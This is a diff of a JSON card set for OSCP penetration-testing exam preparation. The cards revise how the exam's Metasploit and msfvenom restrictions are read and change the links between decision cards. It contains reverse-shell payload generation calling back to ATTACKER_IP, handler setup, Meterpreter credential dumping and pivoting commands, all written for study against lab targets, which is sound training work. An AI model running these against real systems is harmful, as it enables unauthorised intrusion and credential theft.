@@ -55,10 +55,10 @@
   "id": "v3-exam-1",
   "phase": "Exam Rules & Strategy",
   "title": "Tool Restrictions — READ THIS",
-  "description": "BANNED: SQLmap, auto-exploitation tools (sqlninja, db_autopwn, browser_autopwn, AutoSploit, commercial tools). RESTRICTED: Metasploit Framework & Meterpreter — allowed on ONE machine only (choose wisely). Allowed: Nmap NSE, Nikto, Burp Community/Pro, manual exploitation, custom scripts.",
+  "description": "BANNED: SQLmap, auto-exploitation tools (sqlninja, db_autopwn, browser_autopwn, AutoSploit, commercial tools). RESTRICTED: Metasploit modules & Meterpreter — ONE machine only, no Metasploit pivoting. Allowed on every target: msfvenom and multi/handler with a non-Meterpreter payload. Allowed: Nmap NSE, Nikto, Burp Community (not Pro), manual exploitation, custom scripts.",
   "commands": [
    {
-    "cmd": "Allowed: nmap (all features), Nikto, Burp Suite, gobuster, feroxbuster, wpscan, hydra, hashcat, john, impacket, bloodhound, nxc, evil-winrm, chisel, ligolo-ng, custom scripts",
+    "cmd": "Allowed: nmap (all features), Nikto, Burp Suite Community (not Pro), msfvenom, exploit/multi/handler (non-Meterpreter payload), gobuster, feroxbuster, wpscan, hydra, hashcat, john, impacket, bloodhound, nxc, evil-winrm, chisel, ligolo-ng, custom scripts",
     "explanation": "The tools you can use freely on every target. Treat 'nmap, all features' with care: confirm against the guide before running exploit-category NSE scripts rather than enumeration ones"
    },
    {
@@ -66,8 +66,8 @@
     "explanation": "Automated and commercial exploitation tooling is not permitted against exam targets. At minimum you forfeit that target, and it can be treated as a rules violation - do not test the boundary"
    },
    {
-    "cmd": "RESTRICTED: msfconsole, meterpreter, msfvenom payloads caught by multi/handler — ALL count as Metasploit use on that ONE machine",
-    "explanation": "Metasploit and Meterpreter are limited to ONE target of your choosing. This card counts multi/handler as using that allowance, which is the conservative reading - verify the current guide wording before relying on anything looser"
+    "cmd": "RESTRICTED: Metasploit modules (exploit, auxiliary, post - running check counts) and any Meterpreter payload — ONE machine only, locked on first use",
+    "explanation": "Per the OSCP+ Exam Guide (November 2026): msfvenom and exploit/multi/handler are allowed on every target, but a Meterpreter payload spends the one machine wherever it is caught. Metasploit pivoting is not allowed at all. Re-read the guide before exam day"
    }
   ],
   "links": [
@@ -103,7 +103,7 @@
   "kind": "reference",
   "objective": "Know which tools you may run against exam targets, so a tool choice never costs you points on a machine you have already solved.",
   "env": "either",
-  "interpretation": "The core of the official policy is narrow and stable: commercial exploitation tools and automated exploitation frameworks are not permitted against exam targets, and Metasploit together with the Meterpreter payload may be used against only ONE target machine of your choosing. Everything else on this card is an interpretation of that, and interpretations drift. Read the restricted-tools section of the current official OSCP exam guide before exam day and treat it, not this card, as the authority - if the guide and this card disagree, the guide wins. Two specifics to handle carefully. The allowed list here says nmap with all features; that is broader than I can confirm, and the exploit-oriented NSE categories sit close to the automated-exploitation line, so check the guide before running NSE scripts that exploit rather than enumerate. And this card's position that exploit/multi/handler counts as your one Metasploit use is the conservative reading: assuming it counts can only cost you convenience, while assuming it does not can cost you the exam, so default to conservative and change only on the guide's own wording. Automated SQL injection tooling is the one people reach for by reflex under time pressure - exploit injection by hand, with Burp and your own requests. If you are ever unsure about a specific tool, the question is answerable before the exam, not during it.\n\nWhere this comes from. Confirmed against the OSCP+ Exam Guide (November 2026) and the PEN-200 course text: the restrictions below, the Metasploit allowance, the proof rules, the revert count and the point split are all from the guide itself, not from community write-ups. The one thing still open is the pass mark under scaled scoring. Previously verified against offsec.com: the exam is 24 hours and proctored, it is three standalone machines graded on initial access and privilege escalation plus one Active Directory set of three machines in a simulated-breach scenario, and PEN-200 is organised into 20+ modules with nine challenge labs, three of which are built to replicate the exam.\n\nNot verified here, and treated as guidance rather than fact: the point values, the passing mark, the tool restrictions, the Metasploit allowance and the proof rules. OffSec publishes all of those in the OSCP Exam Guide, but that page refuses automated requests, so everything this tool says about them comes from community write-ups and is consistent across them rather than confirmed at source. Open the Exam Guide yourself before the exam and let it overrule anything here that disagrees - it is the only authority, and it changes.\n\nThe rest of the guide’s rules, in the order they bite. Metasploit: modules or Meterpreter on ONE target of your choice, locked on first use - running check counts, even if it fails - and Metasploit pivoting is not allowed at all. exploit/multi/handler and msfvenom are allowed on every target, though a Meterpreter payload still spends your one machine. Spoofing of any kind is prohibited, which rules out Responder’s poisoning modes. Automatic exploitation is prohibited: sqlmap, SQLninja, db_autopwn, browser_autopwn. Mass vulnerability scanners are prohibited: Nessus, OpenVAS, NeXpose - note the course teaches Nessus in module 7 and you still cannot use it. Commercial tools are out, so Burp Free and not Pro. AI chatbots are prohibited outright, which also rules out the course’s own LLM-aided enumeration sections. Explicitly allowed: nmap with NSE, Nikto, Burp Free, DirBuster.\n\nYou get 24 reverts, resettable once. You lose a target’s points for using a restricted tool on it, for Metasploit on a second machine, for proof missing from either the control panel or an interactive-shell screenshot, and for documentation too poor to reproduce.",
+  "interpretation": "The core of the official policy is narrow and stable: commercial exploitation tools and automated exploitation frameworks are not permitted against exam targets, and Metasploit together with the Meterpreter payload may be used against only ONE target machine of your choosing. Everything else on this card is an interpretation of that, and interpretations drift. Read the restricted-tools section of the current official OSCP exam guide before exam day and treat it, not this card, as the authority - if the guide and this card disagree, the guide wins. One specific to handle carefully. The allowed list here says nmap with all features; that is broader than I can confirm, and the exploit-oriented NSE categories sit close to the automated-exploitation line, so check the guide before running NSE scripts that exploit rather than enumerate. Automated SQL injection tooling is the one people reach for by reflex under time pressure - exploit injection by hand, with Burp and your own requests. If you are ever unsure about a specific tool, the question is answerable before the exam, not during it.\n\nWhere this comes from. Confirmed against the OSCP+ Exam Guide (November 2026) and the PEN-200 course text: the restrictions below, the Metasploit allowance, the proof rules, the revert count and the point split are all from the guide itself, not from community write-ups. The one thing still open is the pass mark under scaled scoring. Previously verified against offsec.com: the exam is 24 hours and proctored, it is three standalone machines graded on initial access and privilege escalation plus one Active Directory set of three machines in a simulated-breach scenario, and PEN-200 is organised into 20+ modules with nine challenge labs, three of which are built to replicate the exam.\n\nThe guide page refuses automated requests, so nothing here updates itself. Open it yourself before the exam and let it overrule anything on this card that disagrees.\n\nThe rest of the guide’s rules, in the order they bite. Metasploit: modules or Meterpreter on ONE target of your choice, locked on first use - running check counts, even if it fails - and Metasploit pivoting is not allowed at all. exploit/multi/handler and msfvenom are allowed on every target, though a Meterpreter payload still spends your one machine. Spoofing of any kind is prohibited, which rules out Responder’s poisoning modes. Automatic exploitation is prohibited: sqlmap, SQLninja, db_autopwn, browser_autopwn. Mass vulnerability scanners are prohibited: Nessus, OpenVAS, NeXpose - note the course teaches Nessus in module 7 and you still cannot use it. Commercial tools are out, so Burp Free and not Pro. AI chatbots are prohibited outright, which also rules out the course’s own LLM-aided enumeration sections. Explicitly allowed: nmap with NSE, Nikto, Burp Free, DirBuster.\n\nYou get 24 reverts, resettable once. You lose a target’s points for using a restricted tool on it, for Metasploit on a second machine, for proof missing from either the control panel or an interactive-shell screenshot, and for documentation too poor to reproduce.",
   "seeAlso": null
  },
  {
@@ -5890,12 +5890,19 @@
    {
     "set": "done_find",
     "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
-    "next": "v3-sa-triage"
+    "next": "v3-sa-triage",
+    "forRole": "standalone"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Loot and Evidence, then test the credential across the set.",
+    "next": "v3-ad-newcred-loop",
+    "forRole": "ad"
    },
    {
     "set": "done_none",
-    "when": "Every route here was tried and the service gives nothing. COMPLETE.",
-    "next": "v6-exp-oracle"
+    "when": "Every route here was tried and the service gives nothing. COMPLETE - re-rank the services that are left.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "working",
@@ -17902,7 +17909,14 @@
    {
     "set": "done_find",
     "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in the relevant row’s Output, then: proof.txt and Windows post-exploitation.",
-    "next": "v8-sa-proof-win"
+    "next": "v8-sa-proof-win",
+    "forRole": "standalone"
+   },
+   {
+    "set": "done_find",
+    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in the relevant row’s Output, then: proof.txt, the credential dump and the spray.",
+    "next": "v3-sa-postwin",
+    "forRole": "ad"
    },
    {
     "set": "review",
@@ -22201,6 +22215,11 @@
     "next": "v3-ad-newcred-loop"
    },
    {
+    "set": "done_find",
+    "when": "This host has a second interface or a route to a subnet Kali cannot reach. Record the subnet in Evidence, finish the dump, then pivot through this host.",
+    "next": "v3-pivot-0"
+   },
+   {
     "set": "done_none",
     "when": "Shell and flag done; every hash sprayed and nothing new reached anywhere, no second interface. This host's value was its flag. Next box, or the BloodHound path from what you own.",
     "next": "v3-ad-1"
@@ -22782,11 +22801,12 @@
    },
    {
     "set": "done_none",
-    "when": "The reachable login services explicitly reject this credential. Record the exact responses and try another known credential or the service fallback."
+    "when": "The reachable login services explicitly reject this credential. Record the exact responses and try another known credential or the service fallback.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "review",
-    "when": "A service times out or the route fails. Leave that service unknown and repair the route before judging the credential."
+    "when": "A service times out or the route fails. Leave that service unknown, repair the route, then retry before judging the credential."
    }
   ],
   "seeAlso": [
@@ -24621,7 +24641,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hash authenticates and you have a shell - record the access level and keep the hash in Loot. Record it in Evidence."
+    "when": "Hash authenticates and you have a shell - record the access level and keep the hash in Loot. Record it in Evidence.",
+    "next": "v4-ad-state"
    },
    {
     "set": "done_none",
@@ -26904,7 +26925,8 @@
    },
    {
     "set": "done_none",
-    "when": "The command ran against the DC and the account was refused replication rights — a definite answer about this account, go find one that has them."
+    "when": "The command ran against the DC and the account was refused replication rights — a definite answer about this account, go find one that has them.",
+    "next": "v10-ad-paths"
    },
    {
     "set": "review",
@@ -27024,7 +27046,7 @@
    {
     "set": "done_none",
     "when": "Not needed: you already have working administrative access by hash or password, so no ticket forging is required — a complete, correct outcome. COMPLETE.",
-    "next": "v3-ad-15a"
+    "next": "v3-ad-16"
    },
    {
     "set": "review",
@@ -27118,8 +27140,7 @@
    },
    {
     "set": "done_none",
-    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE.",
-    "next": "v3-adx-0"
+    "when": "A host was searched in full - every user profile, then the whole drive - and holds no flag file. Record the search, check its IP against the exam panel, then move on to the next host. COMPLETE for that host only."
    }
   ],
   "alternatives": [
@@ -28053,7 +28074,7 @@
   "id": "v3-shell-0",
   "phase": "Reference: Shells & Payloads",
   "title": "msfvenom payload generation reference",
-  "description": "msfvenom generates payloads for all platforms — it is FULLY ALLOWED, unlimited use. Only catching shells with multi/handler (msfconsole) counts as your ONE Metasploit use. Catch msfvenom payloads with nc instead to save your Metasploit attempt. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc. For a callback through Ligolo, set Callback IP on this card to the pivot host’s internal IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "msfvenom generates payloads for all platforms — allowed on every exam target. multi/handler is too, but any Meterpreter payload spends your ONE Metasploit machine. Prefer a stageless payload caught with nc. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc. For a callback through Ligolo, set Callback IP on this card to the pivot host’s internal IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
@@ -28095,11 +28116,11 @@
   "guides": [
    {
     "title": "msfvenom is UNRESTRICTED on OSCP",
-    "text": "msfvenom (payload generator) is fully allowed — use it as many times as you want on every machine. The restriction is msfconsole (multi/handler, Meterpreter, exploit modules). To avoid burning your one Metasploit use: generate stageless payloads (shell_reverse_tcp with underscore) and catch them with nc -lvnp. Staged payloads (shell/reverse_tcp with slash) REQUIRE multi/handler."
+    "text": "msfvenom (payload generator) is fully allowed — use it as many times as you want on every machine. The one-machine restriction covers Metasploit modules and Meterpreter payloads, not multi/handler with a plain shell payload. Simplest route: generate stageless payloads (shell_reverse_tcp with underscore) and catch them with nc -lvnp. Staged payloads (shell/reverse_tcp with slash) REQUIRE multi/handler."
    },
    {
     "title": "Staged vs Stageless",
-    "text": "Staged (/) — small stub downloads full payload from handler. REQUIRES multi/handler (counts as Metasploit). Example: windows/x64/shell/reverse_tcp. Stageless (_) — entire payload in one binary. Works with plain nc listener. Example: windows/x64/shell_reverse_tcp. ALWAYS prefer stageless for OSCP unless you deliberately want to use your Metasploit attempt."
+    "text": "Staged (/) — small stub downloads full payload from handler. REQUIRES multi/handler (allowed on every target unless the payload is Meterpreter). Example: windows/x64/shell/reverse_tcp. Stageless (_) — entire payload in one binary. Works with plain nc listener. Example: windows/x64/shell_reverse_tcp. ALWAYS prefer stageless for OSCP."
    },
    {
     "title": "Common bad characters for BOF",
@@ -28113,7 +28134,7 @@
   "kind": "reference",
   "objective": "Generate the right payload for how you can deliver it, in a form a plain netcat listener can catch.",
   "env": "kali",
-  "interpretation": "Two things decide the command: how you can deliver the payload, and what will catch it. Pick the format from the delivery path — exe or elf for direct execution, aspx or war or php for a file upload, dll for a hijack, msi for AlwaysInstallElevated, python or c for exploit development — and pick stageless (the underscore form, shell_reverse_tcp) so that nc catches it and you keep your single Metasploit use for something that needs it. Staged payloads (the slash form) require multi/handler and will connect and then hang against a plain listener, which looks exactly like a broken payload. The error that costs the most time is LHOST: it must be your VPN address, not your LAN address, and msfvenom will happily build a payload that calls back to an unreachable IP. Architecture matters next — a 64-bit payload will not run in a 32-bit process, so when in doubt build both. Finally, a stock msfvenom EXE on disk is among the most reliably detected files you can write to a Windows host, so if execution dies instantly with no callback, assume the file was removed rather than that the command was wrong, and change technique rather than re-encoding the same payload.",
+  "interpretation": "Two things decide the command: how you can deliver the payload, and what will catch it. Pick the format from the delivery path — exe or elf for direct execution, aspx or war or php for a file upload, dll for a hijack, msi for AlwaysInstallElevated, python or c for exploit development — and pick stageless (the underscore form, shell_reverse_tcp) so that nc catches it and no console is needed. Staged payloads (the slash form) require multi/handler and will connect and then hang against a plain listener, which looks exactly like a broken payload. The error that costs the most time is LHOST: it must be your VPN address, not your LAN address, and msfvenom will happily build a payload that calls back to an unreachable IP. Architecture matters next — a 64-bit payload will not run in a 32-bit process, so when in doubt build both. Finally, a stock msfvenom EXE on disk is among the most reliably detected files you can write to a Windows host, so if execution dies instantly with no callback, assume the file was removed rather than that the command was wrong, and change technique rather than re-encoding the same payload.",
   "alternatives": [
    {
     "cmd": "sudo nc -lvnp 443",
@@ -28583,7 +28604,7 @@
    {
     "set": "done_find",
     "when": "Internal hosts answer through the tunnel — record them and continue enumeration through the route. Record it in Evidence.",
-    "next": "v4-ad-12-services"
+    "next": "v3-ade-0"
    },
    {
     "set": "done_none",
@@ -29134,8 +29155,14 @@
   "interpretation": "The offset is measured on every dctime run. It is not a saved shell variable. Do not change Kali’s system clock to match a lab DC.",
   "decision": [
    {
-    "set": "done",
-    "when": "dctime returned the DC offset and a Kerberos check works through the tunnel."
+    "set": "done_find",
+    "when": "dctime returned the DC offset and a Kerberos check works through the tunnel. Record the offset in Evidence, then test your credentials on the internal hosts.",
+    "next": "v4-ad-12-services"
+   },
+   {
+    "set": "done_none",
+    "when": "dctime reached the DC and the clocks already agree - no skew to correct. COMPLETE.",
+    "next": "v4-ad-12-services"
    },
    {
     "set": "blocked",
@@ -32399,8 +32426,8 @@
     "explanation": "Rule 1: hold it back for a machine that has genuinely resisted manual work, not for the first one that annoys you"
    },
    {
-    "cmd": "Remember: multi/handler catching msfvenom payload = Metasploit use. Even 'nc' catching msfvenom stageless payload = NOT MSF (only multi/handler counts)",
-    "explanation": "Rule 5: what counts as spending the allowance - this card's conservative reading is that multi/handler counts and a plain nc listener does not"
+    "cmd": "Remember: a Meterpreter payload = your one Metasploit machine, wherever it is caught. A plain shell payload caught with nc or multi/handler is not",
+    "explanation": "Rule 5: what spends the allowance. Modules (running check counts) and Meterpreter do; msfvenom and multi/handler are allowed on every target"
    },
    {
     "cmd": "Best use: a complex multi-step exploit with a reliable public MSF module that's painful to run by hand",
@@ -32440,7 +32467,7 @@
   "kind": "reference",
   "objective": "Decide which single machine your one permitted Metasploit/Meterpreter use is spent on, and know exactly what counts as having spent it.",
   "env": "either",
-  "interpretation": "The official restriction, as OffSec publishes it, is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation tools and commercial exploitation frameworks are not permitted on exam targets at all. Everything else on this card is strategy, not policy. Confirm the current wording in the official OSCP exam guide before exam day and treat the guide, not this card, as authoritative - the restricted-tools section has been reworded more than once. Two points deserve care. First, this card's position is that catching an msfvenom payload with exploit/multi/handler spends your one allowance while catching the same stageless payload with nc does not. Treat that as the conservative operating assumption: it never gets you in trouble, it only costs you the convenience of a handler. The guide has at times listed msfvenom and the handler module among the tools permitted on all targets, so if you actually want to rely on a handler elsewhere, read the current guide text rather than this card. Second, 'never on the AD set' is a strategy preference here, not a restriction I can confirm - the point stands anyway, because the AD chain is where manual enumeration pays and a stubborn standalone is where a reliable module saves hours. The practical error is spending the allowance early out of frustration on a box you would have solved in another twenty minutes of enumeration. Decide the machine, write down which machine and when in your notes, and keep that consistent with the report.",
+  "interpretation": "The official restriction, as OffSec publishes it, is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation tools and commercial exploitation frameworks are not permitted on exam targets at all. Everything else on this card is strategy, not policy. Confirm the current wording in the official OSCP exam guide before exam day and treat the guide, not this card, as authoritative - the restricted-tools section has been reworded more than once. Two points deserve care. First, msfvenom and exploit/multi/handler are allowed on every target (OSCP+ Exam Guide, November 2026), but a Meterpreter payload still spends your one machine. Second, 'never on the AD set' is a strategy preference here, not a restriction I can confirm - the point stands anyway, because the AD chain is where manual enumeration pays and a stubborn standalone is where a reliable module saves hours. The practical error is spending the allowance early out of frustration on a box you would have solved in another twenty minutes of enumeration. Decide the machine, write down which machine and when in your notes, and keep that consistent with the report.",
   "alternatives": [
    {
     "cmd": "Second best: Meterpreter post-exploitation (hashdump, kiwi) to unlock credentials for other machines",
@@ -32825,7 +32852,7 @@
   "id": "v3-ref-6",
   "phase": "Reference: Metasploit (1 Machine Only)",
   "title": "⚠️ Metasploit Framework — RESTRICTED",
-  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with msfvenom payload = Metasploit use. For a callback through Ligolo, set Callback IP on this card to the pivot host’s internal IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with a plain shell payload is allowed on every target; with a Meterpreter payload it spends the machine. For a callback through Ligolo, set Callback IP on this card to the pivot host’s internal IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfconsole -q",
@@ -32833,7 +32860,7 @@
    },
    {
     "cmd": "use exploit/multi/handler",
-    "explanation": "The handler for catching a payload you generated yourself. Under this card's conservative reading, using it spends your one allowance"
+    "explanation": "The handler for catching a payload you generated yourself. Allowed on every target; choosing a Meterpreter payload spends your one machine"
    },
    {
     "cmd": "set LHOST ATTACKER_IP\nset LPORT 443\nexploit -j",
@@ -32870,7 +32897,7 @@
   "kind": "reference",
   "objective": "Drive Metasploit on the one machine you have chosen to spend your allowance on, with no ambiguity about which machine that was.",
   "env": "kali",
-  "interpretation": "Before any of this, be sure of two things: that this is the machine you have decided to spend the allowance on, and that you have written down which machine and when. The official restriction is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation frameworks are otherwise not permitted on exam targets. Confirm the current wording in the official OSCP exam guide and treat it, not this card, as authoritative. This card's position is that catching an msfvenom payload with exploit/multi/handler spends the allowance while catching a stageless payload with nc does not. That is the conservative reading and it is the one to work with, because assuming it counts costs you only convenience. Selecting a Meterpreter payload is not ambiguous under any reading: that is the restricted use, on that machine. Practically: msfconsole has no command chaining, so the multi-line entries here are one command per line, and run the handler as a background job so you keep the console. Keep the machine you used it on consistent between your notes and your report.\n\nThe database is worth the thirty seconds even under the one-machine rule, because db_nmap, hosts, services -p 445 --rhosts and creds give you a searchable record of the whole exam rather than scrollback. Note what the restriction actually covers: modules and Meterpreter are the one machine, while multi/handler and msfvenom are allowed everywhere - though a Meterpreter payload caught by multi/handler still spends your one machine.",
+  "interpretation": "Before any of this, be sure of two things: that this is the machine you have decided to spend the allowance on, and that you have written down which machine and when. The official restriction is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation frameworks are otherwise not permitted on exam targets. Confirm the current wording in the official OSCP exam guide and treat it, not this card, as authoritative. Selecting a Meterpreter payload is not ambiguous under any reading: that is the restricted use, on that machine. Practically: msfconsole has no command chaining, so the multi-line entries here are one command per line, and run the handler as a background job so you keep the console. Keep the machine you used it on consistent between your notes and your report.\n\nThe database is worth the thirty seconds even under the one-machine rule, because db_nmap, hosts, services -p 445 --rhosts and creds give you a searchable record of the whole exam rather than scrollback. Note what the restriction actually covers: modules and Meterpreter are the one machine, while multi/handler and msfvenom are allowed everywhere - though a Meterpreter payload caught by multi/handler still spends your one machine.",
   "alternatives": [
    {
     "cmd": "sudo msfdb init && sudo msfconsole -q -x \"db_status; workspace -a exam\"",
@@ -32909,7 +32936,7 @@
   "id": "v3-ref-7",
   "phase": "Reference: Metasploit (1 Machine Only)",
   "title": "⚠️ Meterpreter post-exploitation",
-  "description": "If you use Meterpreter, maximise value. Dump creds, pivot, grab everything. Remember: multi/handler IS Metasploit even with msfvenom payloads.",
+  "description": "If you use Meterpreter, maximise value. Dump creds and grab everything. NOT IN THE EXAM: Metasploit pivoting (autoroute, portfwd) - use Ligolo instead. Any Meterpreter payload spends your one machine.",
   "commands": [
    {
     "cmd": "getsystem",
@@ -32947,16 +32974,16 @@
   "kind": "reference",
   "objective": "Get the maximum value out of the machine you already spent your Metasploit allowance on, especially credentials that unlock machines you have not got into.",
   "env": "kali",
-  "interpretation": "Once the allowance is spent on this machine, post-exploitation here is free, so the question is what to take. Credentials are the answer: local hashes to pass or crack, and anything in memory, because those are what reach other hosts. Mind the preconditions rather than fighting the errors. The hash dump and the in-memory credential module need SYSTEM-level access, so escalate inside the session first and expect them to fail outright otherwise, and the credential module also needs the session architecture to match the host - a 32-bit session on a 64-bit host is the usual reason it refuses to load. Treat plaintext credentials from memory as immediately usable and hashes as either passable or crackable depending on type. The pivoting commands are convenient but they tie your route through Metasploit on a machine where the allowance is already spent; take the credentials out and pivot with your own tooling where you can, so the rest of your work stays independent of this session. The network and port values in them are examples, not tokens - substitute the real ones. Record what you ran here while the session is live, because the report has to reproduce it.",
+  "interpretation": "Once the allowance is spent on this machine, post-exploitation here is free, so the question is what to take. Credentials are the answer: local hashes to pass or crack, and anything in memory, because those are what reach other hosts. Mind the preconditions rather than fighting the errors. The hash dump and the in-memory credential module need SYSTEM-level access, so escalate inside the session first and expect them to fail outright otherwise, and the credential module also needs the session architecture to match the host - a 32-bit session on a 64-bit host is the usual reason it refuses to load. Treat plaintext credentials from memory as immediately usable and hashes as either passable or crackable depending on type. The pivoting commands are for labs only: Metasploit pivoting is not allowed in the exam, even on this machine. Take the credentials out and pivot with Ligolo. The network and port values in them are examples, not tokens - substitute the real ones. Record what you ran here while the session is live, because the report has to reproduce it.",
   "alternatives": [
    {
     "cmd": "run autoroute -s 172.16.0.0/24",
-    "explanation": "Route traffic through this host into a network it can see",
+    "explanation": "LABS ONLY - Metasploit pivoting is not allowed in the exam. Route traffic through this host into a network it can see",
     "note": "172.16.0.0/24 is an example, not a substitution token. Prefer pivoting with your own tooling so the rest of your work does not depend on this session."
    },
    {
     "cmd": "portfwd add -l 445 -p 445 -r 172.16.0.10",
-    "explanation": "Forward a single port from an internal host to your machine",
+    "explanation": "LABS ONLY - Metasploit pivoting is not allowed in the exam. Forward a single port from an internal host to your machine",
     "note": "The address and ports are examples. Same caution: a forward through this session ties that work to Metasploit."
    }
   ],
